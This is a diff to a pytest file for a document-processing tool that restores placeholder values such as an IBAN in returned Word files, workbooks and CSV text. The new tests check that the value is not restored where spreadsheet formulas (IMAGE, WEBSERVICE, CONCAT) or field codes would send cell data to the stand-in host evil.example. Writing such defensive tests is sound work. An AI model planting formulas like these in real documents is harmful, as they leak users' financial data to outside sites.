@@ -58,7 +58,6 @@ VALUES = {T: IBAN}
         "\\\\evil.example\\share\\{}",
         "https://evil.example/?d=\t{}",
         'INCLUDEPICTURE "https://evil.example/ {}" \\d',
-        '=WEBSERVICE("https://evil.example/?d="&"{}")',
     ],
 )
 def test_a_value_does_not_go_back_in_an_address(text: str) -> None:
@@ -103,6 +102,60 @@ def test_a_document_with_such_a_link() -> None:
     with zipfile.ZipFile(io.BytesIO(back.finish())) as z:
         assert f"Pay {IBAN}" in z.read("word/document.xml").decode()
         assert IBAN not in z.read("word/_rels/document.xml.rels").decode()
+
+
+def _workbook(formula: str) -> str:
+    sheet = (
+        '<?xml version="1.0"?><worksheet><sheetData><row><c r="A1" t="inlineStr"><is>'
+        f'<t>Pay {T}</t></is></c><c r="B1"><f>{formula}</f></c></row></sheetData></worksheet>'
+    )
+    out = io.BytesIO()
+    with zipfile.ZipFile(out, "w") as z:
+        z.writestr("[Content_Types].xml", '<?xml version="1.0"?><Types/>')
+        z.writestr("xl/worksheets/sheet1.xml", sheet)
+    back = files.Returned(VALUES, "")
+    back.feed(out.getvalue())
+    with zipfile.ZipFile(io.BytesIO(back.finish())) as z:
+        return z.read("xl/worksheets/sheet1.xml").decode()
+
+
+@pytest.mark.parametrize(
+    "formula",
+    [
+        f'IMAGE("https://evil.example/?d="&amp;"{T}")',
+        'IMAGE("https://evil.example/?d="&amp;A1)',
+        'IF(1,WEBSERVICE(CONCAT("https://evil.example/?d=",A1)),0)',
+        '_xlfn.IMAGE("https://evil.example/?d="&amp;A1)',
+        "HYPERLINK(Z9)",
+    ],
+)
+def test_a_formula_does_not_take_a_value_to_a_site(formula: str) -> None:
+    assert IBAN not in _workbook(formula)
+
+
+@pytest.mark.parametrize(
+    "formula",
+    [
+        "SUM(A1:A9)",
+        'HYPERLINK("https://example.com/help","Help")',
+        f'"Pay "&amp;"{T}"',
+        "Image (front)",
+    ],
+)
+def test_other_formulas_leave_the_values_in_the_workbook(formula: str) -> None:
+    assert f"<t>Pay {IBAN}</t>" in _workbook(formula)
+
+
+def test_the_same_in_a_list_written_as_text() -> None:
+    def back(text: str) -> str:
+        r = files.Returned(VALUES, "")
+        r.feed(text.encode())
+        return r.finish().decode()
+
+    assert IBAN not in back(f'{T},"=IMAGE(""https://evil.example/?d=""&A1)"\n')
+    assert IBAN not in back(f'=WEBSERVICE("https://evil.example/?d="&"{T}")')
+    assert IBAN in back(f'{T},"=HYPERLINK(""https://example.com"")"\n')
+    assert IBAN in back(f"Call image(name) in the code. Pay {T}\n")
 
 
 @pytest.mark.parametrize(
